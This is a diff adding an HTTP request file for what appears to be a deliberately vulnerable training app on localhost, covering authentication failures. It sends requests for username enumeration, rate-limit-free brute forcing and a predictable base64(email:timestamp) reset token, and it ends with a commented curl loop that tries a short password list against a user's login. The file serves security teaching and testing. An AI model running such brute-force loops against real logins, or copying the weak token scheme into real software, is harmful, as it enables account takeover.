@@ -1,0 +1,33 @@
+### A07 — Identification & Authentication Failures
+
+@host = 127.0.0.1:3000
+
+### Username enumeration via distinct error messages
+POST http://{{host}}/a07/login HTTP/1.1
+Host: {{host}}
+Content-Type: application/x-www-form-urlencoded
+
+username=does-not-exist&password=x
+
+### Brute force — no rate limit, no lockout
+POST http://{{host}}/a07/login HTTP/1.1
+Host: {{host}}
+Content-Type: application/x-www-form-urlencoded
+
+username=alice&password=password1
+
+### Predictable reset token — base64(email:unix_seconds)
+GET http://{{host}}/a07/reset-token?email=alice@example.com HTTP/1.1
+Host: {{host}}
+
+### Patched — generic error, attempts tracked, secure session regenerate
+POST http://{{host}}/a07/patched/login HTTP/1.1
+Host: {{host}}
+Content-Type: application/x-www-form-urlencoded
+
+username=alice&password=password123
+
+# curl Intruder-style brute force:
+#   for p in password password1 password123 hunter2 admin; do
+#     curl -s -d "username=alice&password=$p" http://127.0.0.1:3000/a07/login
+#   done
